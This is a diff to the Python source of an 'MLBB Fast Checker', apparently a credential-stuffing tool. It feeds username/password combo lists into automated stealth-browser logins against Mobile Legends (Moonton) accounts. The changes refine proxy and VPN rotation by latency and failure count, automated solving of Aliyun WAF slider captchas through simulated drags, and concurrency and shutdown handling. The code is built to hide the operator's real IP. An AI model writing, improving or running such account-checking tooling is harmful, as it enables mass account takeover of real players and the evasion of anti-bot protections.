@@ -344,11 +344,28 @@ def _emergency_cleanup():
 atexit.register(_emergency_cleanup)
 
 _SIG_COUNT = 0
+_ACTIVE_MAIN_LOOP: asyncio.AbstractEventLoop | None = None
+_ACTIVE_MAIN_TASK: asyncio.Task | None = None
+
+
+def _cancel_main_loop_gracefully() -> bool:
+    """Schedule async task cancellation on the running loop instead of tearing down mid-select."""
+    loop = _ACTIVE_MAIN_LOOP
+    task = _ACTIVE_MAIN_TASK
+    if loop is not None and task is not None and not loop.is_closed() and not task.done():
+        try:
+            loop.call_soon_threadsafe(task.cancel)
+            return True
+        except RuntimeError:
+            pass
+    return False
 
 
 def _signal_exit_handler(signum, _frame):
     global _SIG_COUNT
     _SIG_COUNT += 1
+    if _SIG_COUNT == 1 and _cancel_main_loop_gracefully():
+        return
     if _SIG_COUNT >= 2 and _SIG_COUNT < 4:
         return  # Ignore duplicate termination signals while finally: releases leases/Chromium
     raise SystemExit(128 + signum)
@@ -1589,7 +1606,7 @@ def load_done() -> set[str]:
         fp = os.path.join(OUTPUT_DIR, fn)
         if os.path.exists(fp):
             try:
-                with open(fp, 'r', encoding='utf-8', errors='ignore') as f:
+                with open(fp, 'r', encoding='utf-8-sig', errors='ignore') as f:
                     for line in f:
                         line = line.strip()
                         if line and not line.startswith('#'):
@@ -1628,7 +1645,7 @@ def load_combos(path: str) -> list[tuple[str, str]]:
     if not os.path.exists(path):
         p_out(f"{R}[!] File not found: {path}{W}")
         sys.exit(1)
-    with open(path, 'r', encoding='utf-8', errors='ignore') as f:
+    with open(path, 'r', encoding='utf-8-sig', errors='ignore') as f:
         for ln in f:
             ln = ln.strip()
             if not ln or ln.startswith('#'):
@@ -2034,7 +2051,7 @@ def load_proxies(path: str) -> list[str]:
     if not os.path.exists(path):
         return []
     out = []
-    with open(path, 'r', encoding='utf-8', errors='ignore') as f:
+    with open(path, 'r', encoding='utf-8-sig', errors='ignore') as f:
         for ln in f:
             ln = ln.strip()
             if ln and not ln.startswith('#'):
@@ -2266,6 +2283,9 @@ async def test_proxies(raw_proxies, browser=None, concurrency=16, timeout_s: flo
     live = []
     waf_live = []
     for idx, raw, p, ok, reason, ms in results:
+        srv_p = p.get('server', '')
+        if srv_p and (ok or reason in ('HTTP 405 Proxy Error', 'HTTP 429 Proxy Error')):
+            _PROXY_RTT_MS[srv_p] = ms
         if ok and ms <= ping_cap:
             live.append((ms, idx, raw, p))
         else:
@@ -2394,13 +2414,14 @@ async def _human_drag(page, ctx, sx, sy, dist, fast: bool = True):
         await _touch(cdp, "touchEnd", sx + dist, sy, keep=True)
         return True
     except BaseException as e:
-        old_cdp = getattr(page, '_touch_cdp', None)
-        page._touch_cdp = None
-        if old_cdp is not None:
-            try:
-                await old_cdp.detach()
-            except Exception:
-                pass
+        for _cdp_attr in ('_touch_cdp', '_mouse_cdp'):
+            old_cdp = getattr(page, _cdp_attr, None)
+            setattr(page, _cdp_attr, None)
+            if old_cdp is not None:
+                try:
+                    await old_cdp.detach()
+                except Exception:
+                    pass
         if isinstance(e, (asyncio.CancelledError, KeyboardInterrupt, SystemExit)):
             raise
         dbg(f"drag err: {e}")
@@ -3919,6 +3940,8 @@ def _build_proxy_host_resolver_rules() -> str:
 
 
 # ── Smart Browser Launcher (CloakBrowser Keyless / Termux / System Chromium) ─
+_CB_BIN_READY = False
+
 async def launch_browser_smart(headless=True, humanize=True):
     global _LAUNCH_LOCK
     if _LAUNCH_LOCK is None:
@@ -3927,7 +3950,7 @@ async def launch_browser_smart(headless=True, humanize=True):
         return await _launch_browser_smart_locked(headless=headless, humanize=humanize)
 
 async def _launch_browser_smart_locked(headless=True, humanize=True):
-    global _driver_pid, _pw_instance, _USING_STEALTH_PATCH
+    global _driver_pid, _pw_instance, _USING_STEALTH_PATCH, _CB_BIN_READY
     is_root = (os.name != 'nt' and hasattr(os, 'geteuid') and os.geteuid() == 0)
     _bg_kill_args = [
         '--overscroll-history-navigation=0',
@@ -3986,10 +4009,11 @@ async def _launch_browser_smart_locked(headless=True, humanize=True):
         for _try in range(3):
             before_pids = set(_proc_descendants(os.getpid())) if os.name != 'nt' else set()
             try:
-                if _try == 0:
+                if _try == 0 and not _CB_BIN_READY:
                     from cloakbrowser.download import ensure_binary as _ensure_cb_binary
                     try:
                         await asyncio.wait_for(asyncio.to_thread(_ensure_cb_binary, license_key=lic_key or None), timeout=20.0)
+                        _CB_BIN_READY = True
                     except asyncio.TimeoutError:
                         dbg("cloakbrowser ensure_binary timeout 20s; continuing with cached binary")
                 _cb_kw = {'headless': headless, 'humanize': humanize, 'args': _bg_kill_args, 'license_key': lic_key or None}
@@ -4477,6 +4501,7 @@ _CACHE_DIRTY = 0
 _PROXY_FAILS: dict[tuple[str, str], int] = {}
 _PROXY_WAF_STREAK: dict[tuple[str, str], int] = {}
 _PROXY_LOAD: dict[str, int] = {}
+_PROXY_RTT_MS: dict[str, int] = {}
 
 def _calc_multi_vpn_slots(workers: int) -> int:
     w = max(1, int(workers))
@@ -4626,6 +4651,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
                     ok_rot = True
                     _PROXY_FAILS[pk] = 0
                     _PROXY_WAF_STREAK.pop(pk, None)
+                    _PROXY_RTT_MS.pop(srv, None)
                     new_raw = res.get('proxy')
                     if isinstance(new_raw, str) and new_raw:
                         new_p = parse_proxy(new_raw)
@@ -4690,6 +4716,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
                     ok_rot = True
                     _PROXY_FAILS[pk] = 0
                     _PROXY_WAF_STREAK.pop(pk, None)
+                    _PROXY_RTT_MS.pop(srv, None)
                     _LIVE_LOGS.append(f" {c(CYAN)}*{W}  {c(CYAN)}VPN Pool slot #{slot} rotated ✓{W}")
                 else:
                     _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}VPN Pool slot #{slot} failed to rotate{W}")
@@ -4902,6 +4929,21 @@ async def _route_filter(route):
     except Exception:
         await _safe_continue(route)
 
+def _should_rotate_waf_ctx(did_vpn: bool, hard_waf: bool, ctx_waf_hits: int, acct_retries: int, pool_len: int) -> bool:
+    """Rotate context on VPN rotation, unsolved WAF with pool alternatives, or repeated WAFs."""
+    return bool(
+        did_vpn
+        or (hard_waf and pool_len > 1)
+        or ctx_waf_hits >= 2
+        or acct_retries >= 2
+    )
+
+
+def _needs_browser_drag_lock(shared_browser: bool, n_tabs: int) -> tuple[bool, bool]:
+    """Return (use_mouse_lock, bring_front) for CloakBrowser mouse drags."""
+    return True, bool(shared_browser or n_tabs > 1)
+
+
 # ── Worker Task Loop with Proxy & WAF Isolation ─────────────────────────────
 WAVE_REFRESH_EVERY = 1000
 
@@ -4935,7 +4977,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
     async def _cleanup_page(p, close_page: bool = False):
         if p is None:
             return
-        for attr in ('_net_cdp', '_touch_cdp'):
+        for attr in ('_net_cdp', '_touch_cdp', '_mouse_cdp'):
             cdp_s = getattr(p, attr, None)
             if cdp_s is not None:
                 try:
@@ -5114,7 +5156,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         _cands.append((_ci, cand, pk))
                 if _cands:
                     _pref = [x for x in _cands if not (prev_pk and (rotate_ip or attempt > 1) and x[2] == prev_pk)] or _cands
-                    _sel = min(_pref, key=lambda x: _PROXY_LOAD.get(x[1].get('server', ''), 0))
+                    _sel = min(_pref, key=lambda x: (_PROXY_LOAD.get(x[1].get('server', ''), 0), _PROXY_FAILS.get(x[2], 0), _PROXY_RTT_MS.get(x[1].get('server', ''), 1500)))
                     pool_idx, picked = _sel[0], _sel[1]
                 if picked is None:
                     for _pk_clr in [k for k in list(_PROXY_FAILS) if k[0] not in _rot_set and k not in _rot_set and k[0] not in _dead_set and k not in _dead_set]:
@@ -5133,7 +5175,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             _cands2.append((_ci, cand, pk))
                     if _cands2:
                         _pref2 = [x for x in _cands2 if not (prev_pk and (rotate_ip or attempt > 1) and x[2] == prev_pk)] or _cands2
-                        _sel2 = min(_pref2, key=lambda x: _PROXY_LOAD.get(x[1].get('server', ''), 0))
+                        _sel2 = min(_pref2, key=lambda x: (_PROXY_LOAD.get(x[1].get('server', ''), 0), _PROXY_FAILS.get(x[2], 0), _PROXY_RTT_MS.get(x[1].get('server', ''), 1500)))
                         pool_idx, picked = _sel2[0], _sel2[1]
                 if picked is None:
                     _alive_cands = [(i_a, c_a) for i_a, c_a in enumerate(pool) if not _is_dead(c_a) and not _is_rot(c_a)]
@@ -5293,10 +5335,9 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             await p0.wait_for_selector('input[type="password"], #aliyunCaptcha-sliding-slider, .btn_slide, #waf_nc_block', timeout=8000)
         except Exception:
             pass
-        try:
-            await p0.wait_for_selector('input[type="password"]', timeout=400)
-        except Exception:
-            if not await solve_waf(p0, ctx, drag_lock=_mlk, bring_front=(shared_browser or n_tabs > 1)):
+        if not await p0.query_selector('input[type="password"]'):
+            _use_lk, _use_bf = _needs_browser_drag_lock(shared_browser, n_tabs)
+            if not await solve_waf(p0, ctx, drag_lock=(_mlk if _use_lk else None), bring_front=_use_bf):
                 _last_ctx_err = 'solve_waf_false'
                 return False
             try:
@@ -5312,7 +5353,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 const b = document.getElementById('waf_nc_block') || document.getElementById('WAF_NC_WRAPPER');
                 return v(s) || v(b);
             }""")
-            if has_slider and not await solve_waf(p0, ctx, drag_lock=_mlk, bring_front=(shared_browser or n_tabs > 1)):
+            _use_lk2, _use_bf2 = _needs_browser_drag_lock(shared_browser, n_tabs)
+            if has_slider and not await solve_waf(p0, ctx, drag_lock=(_mlk if _use_lk2 else None), bring_front=_use_bf2):
                 _last_ctx_err = 'recheck_slider_false'
                 return False
         except Exception as _sl_e:
@@ -5395,7 +5437,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             still_busy = False
             if inflight_tabs > 0:
                 try:
-                    await asyncio.wait_for(ctx_cond.wait_for(lambda: inflight_tabs == 0), timeout=(20.0 if reason == 'rotate' else 30.0))
+                    await asyncio.wait_for(ctx_cond.wait_for(lambda: inflight_tabs == 0), timeout=(12.0 if reason == 'rotate' else 8.0))
                 except Exception:
                     still_busy = inflight_tabs > 0
         _PERF.record_stall('lock', time.monotonic() - t_rec)
@@ -5577,10 +5619,11 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             raise RuntimeError("OpenVPN rotation failed - stopping worker to protect IP")
                         if _VPNPOOL_CFG.get('api_lease_dead'):
                             raise RuntimeError("ufasproxy lease expired/closed - stopping worker")
-                        _mlk = _get_browser_mouse_lock(cur_browser)
+                        _use_lk_t, _use_bf_t = _needs_browser_drag_lock(shared_browser, n_tabs)
+                        _mlk = _get_browser_mouse_lock(cur_browser) if _use_lk_t else None
                         kind, res_data = await do_login_via_browser(
-                            p_tab, ctx, u, pw, wid, waf_lock=waf_lock,
-                            drag_lock=_mlk, bring_front=(shared_browser or n_tabs > 1),
+                            p_tab, ctx, u, pw, wid, waf_lock=(waf_lock if _use_lk_t else None),
+                            drag_lock=_mlk, bring_front=_use_bf_t,
                         )
                     except Exception as ex:
                         kind, res_data = 'ERR', {'message': str(ex)[:60]}
@@ -5785,7 +5828,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                     _PROXY_WAF_STREAK[pk] = 0
                                     _maybe_rotate_vpnpool_slot(cur_proxy_info)
                         did_vpn = (await vpn_coord.on_waf_or_rate(seen_vpn_ep, 'WAF', browser_state, stats)) if (vpn_coord and _acct_retries[k_id] in (1, 3)) else False
-                        waf_mode = 'rotate' if (did_vpn or (_hard_waf and len(pool) > 1) or ctx_waf_hits >= 2 or _acct_retries[k_id] >= 2) else 'waf_refresh'
+                        waf_mode = 'rotate' if _should_rotate_waf_ctx(did_vpn, _hard_waf, ctx_waf_hits, _acct_retries[k_id], len(pool)) else 'waf_refresh'
                         if not await _recover_ctx(my_gen, waf_mode):
                             raise RuntimeError(f"w{wid}_waf_rec:{_last_ctx_err}")
                     elif kind == 'RATE' or res_data.get('proxy_407') or any(k in err_msg for k in ('TUNNEL', 'PROXY', 'SOCKS', 'CONNECTION_FAILED', 'TIMED_OUT', 'Connection closed', 'Target closed')) or err_msg == 'timeout_waiting_response':
@@ -6164,6 +6207,13 @@ async def _benchmark_vps_capacity(browser, hw: dict | None = None, choose_two_ta
 
 # ── Main Entrypoint ──────────────────────────────────────────────────────────
 async def async_main():
+    global _ACTIVE_MAIN_LOOP, _ACTIVE_MAIN_TASK
+    try:
+        _ACTIVE_MAIN_LOOP = asyncio.get_running_loop()
+        _ACTIVE_MAIN_TASK = asyncio.current_task()
+    except RuntimeError:
+        _ACTIVE_MAIN_LOOP = None
+        _ACTIVE_MAIN_TASK = None
     pa = argparse.ArgumentParser(description='MLBB Fast Checker v9.0 VPN — Cross-Platform (Termux/Linux/Windows)')
     pa.add_argument('combo', nargs='?', default='')
     pa.add_argument('-c', '--combo', dest='combo_flag', type=str, default='', help='Combo file path (alternative positional combo)')
@@ -6871,10 +6921,12 @@ async def async_main():
             f"{vpn_coord.label()} (cmd)" if vpn_cmd else (f"{vpn_coord.label()} (manual-wait)" if vpn_wait else f"{vpn_coord.label()} (cooldown {int(waf_cooldown)}s)")
         )
     )
+    _tabs_arg_pre = max(0, min(3, int(getattr(args, 'tabs', 0) or 0)))
+    _eff_tabs_pre = _tabs_arg_pre if _tabs_arg_pre > 0 else (2 if TWO_TAB else 1)
     _w_cfg_str = (
-        f"AUTO (real CPU/RAM benchmark, {'auto' if auto_two_tab else ('2' if TWO_TAB else '1')}-tab)"
+        f"AUTO (real CPU/RAM benchmark, {'auto' if auto_two_tab else _eff_tabs_pre}-tab)"
         if auto_workers else
-        f"{NUM_CONTEXTS} ctx x {2 if TWO_TAB else 1} tab ({NUM_CONTEXTS * (2 if TWO_TAB else 1)} streams)"
+        f"{NUM_CONTEXTS} ctx x {_eff_tabs_pre} tab ({NUM_CONTEXTS * _eff_tabs_pre} streams)"
     )
     done_in_combo = len(combos) - len(queue)
     _print_box("CONFIGURATION", [
@@ -7243,17 +7295,17 @@ async def async_main():
             num_browsers = 1
         while len(browser_slots) < num_browsers:
             browser_slots.append({'browser': None, 'lock': asyncio.Lock(), 'state': _new_bstate()})
-        if num_browsers > 1:
-            extra_res = await asyncio.gather(*(ensure_browser_slot(si) for si in range(1, num_browsers)), return_exceptions=True)
-            ok_slots = [browser_slots[0]] + [browser_slots[1 + idx] for idx, r in enumerate(extra_res) if not isinstance(r, BaseException) and r is not None]
-            browser_slots[:] = ok_slots
-            num_browsers = len(browser_slots)
-            p_out(f"{c(GREEN)}[*] Sharded browser pool : {num_browsers} Chromium processes x {tabs_per_ctx}-tab ✓{W}")
+        async def _launch_extra_browsers():
+            nonlocal num_browsers
+            if num_browsers > 1:
+                extra_res = await asyncio.gather(*(ensure_browser_slot(si) for si in range(1, num_browsers)), return_exceptions=True)
+                ok_slots = [browser_slots[0]] + [browser_slots[1 + idx] for idx, r in enumerate(extra_res) if not isinstance(r, BaseException) and r is not None]
+                browser_slots[:] = ok_slots
+                num_browsers = len(browser_slots)
+                p_out(f"{c(GREEN)}[*] Sharded browser pool : {num_browsers} Chromium processes x {tabs_per_ctx}-tab ✓{W}")
 
-        # Proxy testing & assignment
-        proxy_assignments = [None] * NUM_CONTEXTS
-        live_pool = None
-        if PROXY_ENABLED:
+        async def _rank_and_assign_proxies():
+            nonlocal live_pool
             raw_p = list(_LEASED_PROXIES_MEM) if vpn_api_url else load_proxies(PROXY_FILE)
             if not raw_p:
                 _empty_msg = (
@@ -7262,7 +7314,8 @@ async def async_main():
                 )
                 p_out(f"\n  {c(RED)}{BD}[!] {_empty_msg}{W}")
                 p_out(f"  {c(GRAY)}Execution aborted automatically to protect your real IP.{W}\n")
-                return
+                return False
+            _PROXY_RTT_MS.clear()
             if vpn_api_url and not getattr(args, 'retest_proxies', False):
                 # Quick latency sort (4.5s cap) ranks fastest first; rotate slow/405 slots in background instead of shrinking pool
                 p_out(f"{c(CYAN)}[*] Ranking {len(raw_p)} gateway proxies by Moonton RTT...{W}")
@@ -7293,16 +7346,26 @@ async def async_main():
                 live_pool = [p[1] for p in fast_cap]
                 for i in range(NUM_CONTEXTS):
                     proxy_assignments[i] = fast_cap[i % len(fast_cap)][1]
-            else:
-                p_out(f"\n  {c(RED)}{BD}[!] All proxy tests failed.{W}")
-                _fail_hint = (
-                    "ufasproxy gateway unreachable or all proxies failed MT API probe."
-                    if vpn_api_url else
-                    "DataImpulse quota exhausted (407 TRAFFIC_EXHAUSTED) or proxies offline."
-                )
-                p_out(f"  {c(GOLD)}Reason: {_fail_hint}{W}")
-                p_out(f"  {c(GRAY)}Execution aborted automatically to protect your real IP.{W}\n")
+                return True
+            p_out(f"\n  {c(RED)}{BD}[!] All proxy tests failed.{W}")
+            _fail_hint = (
+                "ufasproxy gateway unreachable or all proxies failed MT API probe."
+                if vpn_api_url else
+                "DataImpulse quota exhausted (407 TRAFFIC_EXHAUSTED) or proxies offline."
+            )
+            p_out(f"  {c(GOLD)}Reason: {_fail_hint}{W}")
+            p_out(f"  {c(GRAY)}Execution aborted automatically to protect your real IP.{W}\n")
+            return False
+
+        # Proxy testing & multi-browser launch run concurrently in proxy mode
+        proxy_assignments = [None] * NUM_CONTEXTS
+        live_pool = None
+        if PROXY_ENABLED:
+            _, _px_ok = await asyncio.gather(_launch_extra_browsers(), _rank_and_assign_proxies())
+            if not _px_ok:
                 return
+        else:
+            await _launch_extra_browsers()
 
         _PROXY_FAILS.clear()
         _PROXY_WAF_STREAK.clear()
@@ -7721,11 +7784,14 @@ async def async_main():
             p_out(f"{c(GOLD)}[!] Stopped early: workers stopped or refresh failed ({combo_q.qsize():,} accounts remaining unchecked).{W}")
 
 def main():
+    global _ACTIVE_MAIN_LOOP, _ACTIVE_MAIN_TASK
     try:
         asyncio.run(async_main())
     except KeyboardInterrupt:
         p_out(f"\n{Y}Program stopped.{W}")
     finally:
+        _ACTIVE_MAIN_LOOP = None
+        _ACTIVE_MAIN_TASK = None
         _emergency_cleanup()
 
 if __name__ == '__main__':
